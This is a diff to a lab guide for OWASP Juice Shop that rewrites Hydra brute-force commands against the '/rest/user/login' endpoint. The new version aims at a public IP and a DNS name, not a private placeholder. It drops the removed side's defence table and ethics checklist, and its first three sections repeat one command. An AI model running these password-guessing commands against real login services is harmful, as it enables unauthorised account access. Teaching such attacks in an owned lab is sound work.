@@ -214,154 +214,128 @@ http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:
  
 ---
  
-## 2.5 Username Wordlist Option
- 
-**Command**
+# Hydra Commands
+
+**Target: Your own OWASP Juice Shop lab only.**
+
+---
+
+## 1. Basic HTTP Password Testing
+
+**Own AWS VM**
 ```bash
-hydra -L ~/wordlists/usernames.txt -p Test@123 <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json" -V
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt 52.66.217.118 -s 3000 -t 1 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Test one known password against both `admin@juice-sh.op` and `basil@juice-sh.op`.
-**Expected Output (simulated):**
-```
-[ATTEMPT] target 172.31.x.x - login "admin@juice-sh.op" - pass "Test@123"
-[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "Test@123"
-```
- 
----
- 
-## 2.6 Password Wordlist Option
- 
-**Command**
+
+**DNS**
 ```bash
-hydra -l basil@juice-sh.op -P ~/wordlists/passwords.txt <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json" -V
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt juice-shop.example.com -s 3000 -t 1 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Test one known username (`basil@juice-sh.op`) against the full password list.
-**Expected Output (simulated):**
-```
-[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "admin123"
-[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "password1"
-[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "Summer2024!"
-```
- 
+
+**Purpose:**
+- Test the known Juice Shop administrator email.
+- Test passwords from `~/wordlists/passwords.txt`.
+- `-s 3000` specifies the Juice Shop port.
+
+**Note:** Current OWASP Juice Shop versions use JSON for the `/rest/user/login` request. Therefore, this `http-post-form` syntax is a training template and may require adjustment based on the actual request captured in Burp Suite.
+
 ---
- 
-## 2.7 HTTP POST Authentication Testing (Full Combination)
- 
-**Command**
+
+## 2. HTTP Login Testing
+
+**Own AWS VM**
 ```bash
-hydra -L ~/wordlists/usernames.txt -P ~/wordlists/passwords.txt <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json"
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt 52.66.217.118 -s 3000 -t 1 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Test both usernames against every password using Juice Shop's login API endpoint.
-**Expected Output (simulated):**
-```
-Hydra v9.5 starting at 2026-12-11
-[DATA] attacking http-post-form://172.31.x.x:3000/rest/user/login
-[3000][http-post-form] host: 172.31.x.x   login: admin@juice-sh.op   password: admin123
-[3000][http-post-form] host: 172.31.x.x   login: basil@juice-sh.op   password: Test@123
-2 of 2 targets successfully completed, 2 valid passwords found
-```
- 
-> These two matches are **simulated for teaching purposes**. On a real Juice Shop install, run the attack and let Hydra tell you the actual result instead of assuming it in advance.
- 
----
- 
-## 2.8 Parallel Tasks Option
- 
-**Command**
+
+**DNS**
 ```bash
-hydra -L ~/wordlists/usernames.txt -P ~/wordlists/passwords.txt -t 4 <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json"
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt juice-shop.example.com -s 3000 -t 1 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Run 4 login attempts in parallel to speed up testing.
-**Expected Output (simulated):**
-```
-[DATA] max 4 tasks per 1 server, overall 4 tasks
-[3000][http-post-form] host: 172.31.x.x   login: admin@juice-sh.op   password: admin123
-```
- 
+
+**Purpose:**
+- Test username and password authentication through HTTP POST.
+- Identify valid credentials from the password wordlist.
+
 ---
- 
-## 2.9 Stop-on-Success Condition
- 
-**Command**
+
+## 3. Use a Specific Password Wordlist
+
+**Own AWS VM**
 ```bash
-hydra -L ~/wordlists/usernames.txt -P ~/wordlists/passwords.txt -f <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json"
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt 52.66.217.118 -s 3000 -t 1 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Stop the entire attack as soon as one valid login/password pair is found, instead of testing all remaining combinations.
-**Expected Output (simulated):**
-```
-[3000][http-post-form] host: 172.31.x.x   login: admin@juice-sh.op   password: admin123
-1 of 2 targets successfully completed, 1 valid password found
-Hydra finished at 2026-12-11 (stopped on first success)
-```
- 
----
- 
-## 2.10 Output File Option
- 
-**Command**
+
+**DNS**
 ```bash
-hydra -L ~/wordlists/usernames.txt -P ~/wordlists/passwords.txt -o ~/hydra_results.txt <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json"
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt juice-shop.example.com -s 3000 -t 1 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Save discovered valid login pairs to a file for reporting.
-**Expected Output:**
-```
-[3000][http-post-form] host: 172.31.x.x   login: admin@juice-sh.op   password: admin123
-[3000][http-post-form] host: 172.31.x.x   login: basil@juice-sh.op   password: Test@123
-Results saved to ~/hydra_results.txt
-```
- 
+
+**Purpose:**
+- Use a specific password wordlist.
+- Test the known administrator email against the wordlist.
+
 ---
- 
-## 2.11 Display Saved Results
- 
-**Command**
+
+## 4. Increase Threads
+
+**Own AWS VM**
 ```bash
-cat ~/hydra_results.txt
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt 52.66.217.118 -s 3000 -t 4 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** View previously saved Hydra findings.
-**Expected Output:**
-```
-[3000][http-post-form] host: 172.31.x.x   login: admin@juice-sh.op   password: admin123
-[3000][http-post-form] host: 172.31.x.x   login: basil@juice-sh.op   password: Test@123
-```
- 
----
- 
-## 2.12 Authentication Protection, Rate Limiting & Lockout Testing
- 
-| Topic Name | Technique | Purpose | Expected Result |
-|---|---|---|---|
-| Rate Limiting | Limit login attempts per IP per minute (e.g., Nginx `limit_req`, AWS WAF rate rule) | Slows down automated guessing | Hydra attempts start returning HTTP 429 after threshold |
-| Account Lockout | Lock account after N failed attempts (e.g., 5) for a cooldown period | Stops further guessing on that account | Login attempts return "account locked" message even with correct password |
-| CAPTCHA | Require CAPTCHA after repeated failures | Blocks fully automated tools like Hydra | Hydra attempts fail to parse CAPTCHA, attack stops progressing |
-| Multi-Factor Authentication (MFA) | Require OTP/second factor after password check | Password alone is no longer enough to log in | Hydra may find the password but cannot complete login |
-| Strong Password Policy | Enforce minimum length/complexity at registration | Reduces chance of weak passwords in the wordlist matching | Fewer or no matches found during the wordlist attack |
- 
-**Topic Name:** Test Lockout Behavior
-**Command**
+
+**DNS**
 ```bash
-hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json" -V
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt juice-shop.example.com -s 3000 -t 4 http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
 ```
-**Purpose:** Demonstrate what students should see once lockout protection is enabled on the target app.
-**Expected Output (simulated, with lockout enabled):**
-```
-[ATTEMPT] login "admin@juice-sh.op" - pass "admin123" ... failed
-[ATTEMPT] login "admin@juice-sh.op" - pass "password1" ... failed
-[ATTEMPT] login "admin@juice-sh.op" - pass "Summer2024!" ... account locked, try again later
-0 valid passwords found (account locked after 3 attempts)
-```
- 
+
+**Purpose:**
+- Increase password-testing speed.
+- `-t 4` uses four parallel tasks.
+
 ---
- 
-## 2.13 Lab Isolation & Ethics Checklist
- 
-- [ ] VM1 and VM2 are in a private subnet with no public internet exposure.
-- [ ] Security group restricts port 3000 to VM2's IP and the trainer only.
-- [ ] Students are informed this lab is for **authorized training use only**.
-- [ ] Hydra is used **only** against the VM1 Juice Shop instance, never against external or production systems.
-- [ ] Passwords shown for `admin@juice-sh.op` / `basil@juice-sh.op` are simulated teaching examples — students should let Hydra discover the real result on their own instance.
- 
+
+## 5. Stop After Finding a Valid Password
+
+**Own AWS VM**
+```bash
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt 52.66.217.118 -s 3000 -t 1 -f http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
+```
+
+**DNS**
+```bash
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt juice-shop.example.com -s 3000 -t 1 -f http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
+```
+
+**Purpose:**
+- Stop Hydra after finding the first valid credential.
+- `-f` stops the attack after a successful login is identified.
+
 ---
- 
-### End of Lab Document
- 
+
+## 6. Save Output
+
+**Own AWS VM**
+```bash
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt 52.66.217.118 -s 3000 -t 1 -f -o hydra-results.txt http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
+```
+
+**DNS**
+```bash
+hydra -l admin@juice-sh.op -P ~/wordlists/passwords.txt juice-shop.example.com -s 3000 -t 1 -f -o hydra-results.txt http-post-form "/rest/user/login:email=^USER^&password=^PASS^:F=Invalid email or password"
+```
+
+**Purpose:**
+- Save Hydra results to hydra-results.txt.
+- Review the lab results later.
+
+---
+
+## 7. Display Saved Results
+
+```bash
+cat hydra-results.txt
+```
+
+**Purpose:**
+- Display the saved Hydra results.
